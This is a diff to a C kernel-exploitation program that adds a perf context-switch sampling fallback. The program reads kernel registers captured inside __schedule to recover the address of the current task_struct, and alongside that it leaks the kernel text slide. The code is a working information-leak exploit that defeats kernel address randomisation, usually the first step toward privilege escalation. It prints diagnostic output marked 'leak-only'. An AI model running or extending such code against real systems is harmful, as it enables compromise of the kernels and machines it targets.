@@ -277,6 +277,124 @@ static int leak_current_v2(uint64_t g_text, uint64_t *g_cur)
 }
 
 /* ------------------------------------------------------------------------- */
+/* Context-switch event fallback: CPU_CLOCK counts only running time, so a   */
+/* sleeping nanosleep loop may never sample __schedule on munch. The         */
+/* software context-switch event samples the scheduler path directly.        */
+/* ------------------------------------------------------------------------- */
+static int perf_open_cs_self(void)
+{
+    struct perf_event_attr pe;
+    memset(&pe, 0, sizeof(pe));
+    pe.type = PERF_TYPE_SOFTWARE;
+    pe.size = sizeof(pe);
+    pe.config = PERF_COUNT_SW_CONTEXT_SWITCHES;
+    pe.sample_period = 1;
+    pe.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_REGS_INTR;
+    pe.sample_regs_intr = (1ULL << 33) - 1;
+    pe.wakeup_events = 8;
+    pe.exclude_user = 1;
+    pe.exclude_hv = 1;
+    pe.disabled = 1;
+    return (int)syscall(SYS_perf_event_open, &pe, 0, -1, -1, 0);
+}
+
+static int collect_cs_self(struct prec *out, int max, long iterations)
+{
+    int fd = perf_open_cs_self();
+    unsigned char *base, *data;
+    uint64_t data_sz = 1ULL << 20, data_off, head, tail;
+    int n = 0;
+    if (fd < 0) {
+        printf("[!] perf cs open errno=%d (%s)\n", errno, strerror(errno));
+        return -1;
+    }
+    base = mmap(NULL, (size_t)data_sz + 4096, PROT_READ | PROT_WRITE,
+                MAP_SHARED, fd, 0);
+    if (base == MAP_FAILED) {
+        printf("[!] perf cs mmap errno=%d\n", errno);
+        close(fd);
+        return -1;
+    }
+    ioctl(fd, PERF_EVENT_IOC_RESET, 0);
+    ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
+    for (long i = 0; i < iterations; i++) syscall(SYS_sched_yield);
+    ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
+    __sync_synchronize();
+    head = *(volatile uint64_t *)(base + PERF_META_DATA_HEAD);
+    tail = *(volatile uint64_t *)(base + PERF_META_DATA_TAIL);
+    data_off = *(volatile uint64_t *)(base + PERF_META_DATA_OFFSET);
+    data_sz = *(volatile uint64_t *)(base + PERF_META_DATA_SIZE);
+    if (data_off == 0 || data_off > (1ULL << 20)) data_off = 4096;
+    if (data_sz == 0 || data_sz > (1ULL << 20)) data_sz = 1ULL << 20;
+    data = base + data_off;
+    printf("[perf-cs] head=%llu tail=%llu data_off=%llu data_sz=%llu\n",
+           (unsigned long long)head, (unsigned long long)tail,
+           (unsigned long long)data_off, (unsigned long long)data_sz);
+    while (tail < head && n < max) {
+        struct perf_event_header hdr;
+        unsigned char rec[8 + 8 + 8 + PREC_REGS * 8];
+        uint64_t off = tail % data_sz;
+        if (head - tail < sizeof(hdr)) break;
+        ring_copy(data, data_sz, off, &hdr, sizeof(hdr));
+        if (hdr.size < sizeof(hdr) || hdr.size > sizeof(rec) || hdr.size > head - tail) break;
+        ring_copy(data, data_sz, off, rec, hdr.size);
+        if (hdr.type == PERF_RECORD_SAMPLE) {
+            uint64_t regs[PREC_REGS];
+            memcpy(&out[n].ip, rec + 8, 8);
+            memcpy(regs, rec + 8 + 16, sizeof(regs));
+            out[n].sp = regs[31];
+            out[n].x8 = regs[8];
+            out[n].x19 = regs[19];
+            out[n].x20 = regs[20];
+            out[n].x25 = regs[25];
+            n++;
+        }
+        tail += hdr.size;
+    }
+    munmap(base, (size_t)data_sz + 4096);
+    close(fd);
+    return n;
+}
+
+static int leak_current_cs(uint64_t g_text, uint64_t *g_cur)
+{
+    enum { N = 8192 };
+    struct prec *rs = calloc(N, sizeof(*rs));
+    uint64_t vals[64]; int cnt[64], acnt[64];
+    int nv = 0, i, k, n, best = 0, best_agree = 0, in_func = 0;
+    uint64_t bv = 0;
+    uint64_t lo = g_text + MUNCH_OFF_SCHEDULE;
+    uint64_t hi = lo + MUNCH_LEN_SCHEDULE;
+    if (!rs) return 0;
+    n = collect_cs_self(rs, N, 4000);
+    if (n < 0) { free(rs); return 0; }
+    for (i = 0; i < n; i++) {
+        uint64_t v;
+        if (rs[i].ip < lo + 0x44 || rs[i].ip >= hi) continue;
+        in_func++;
+        /* x20 is loaded from rq->curr at __schedule+0x64; prefer the
+         * hardware-loaded pointer, cross-checked against x25=current. */
+        v = rs[i].x20;
+        if (!is_task_ptr(v, g_text)) continue;
+        for (k = 0; k < nv; k++) if (vals[k] == v) break;
+        if (k == nv) { if (nv >= 64) continue; vals[nv] = v; cnt[nv] = 0; acnt[nv] = 0; nv++; }
+        cnt[k]++;
+        if (rs[i].x25 == v && rs[i].ip >= lo + 0x68) acnt[k]++;
+        if (cnt[k] > best || (cnt[k] == best && acnt[k] > best_agree)) {
+            best = cnt[k]; best_agree = acnt[k]; bv = vals[k];
+        }
+    }
+    free(rs);
+    printf("[perf-cs] n=%d in_schedule_window=%d best=%d winner_agree=%d\n",
+           n, in_func, best, best_agree);
+    if (!bv || best < 3 || best_agree < 1) return 0;
+    *g_cur = bv;
+    printf("[+] munch current(cs)=0x%llx hits=%d/%d agree=%d\n",
+           (unsigned long long)bv, best, in_func, best_agree);
+    return 1;
+}
+
+/* ------------------------------------------------------------------------- */
 /* Optional diagnostic: this thread's VMAP stack 16 KiB block, majority vote. */
 /* Leak-only; not needed to compute slide/current.                           */
 /* ------------------------------------------------------------------------- */
@@ -317,7 +435,8 @@ int main(int argc, char **argv)
         if (f >= 0) { ssize_t r = read(f, b, sizeof(b) - 1); close(f); if (r > 0) printf("perf_event_paranoid=%s", b); }
     }
     if (!leak_slide(&g_text)) { rc = 2; goto out; }
-    if (!leak_current_v2(g_text, &g_cur)) rc = 3;
+    if (!leak_current_v2(g_text, &g_cur) &&
+        !leak_current_cs(g_text, &g_cur)) rc = 3;
     if (argc > 1 && !strcmp(argv[1], "stack")) leak_own_stack();
 out:
     printf("=== leak-only result rc=%d text=%s current=%s ===\n", rc,
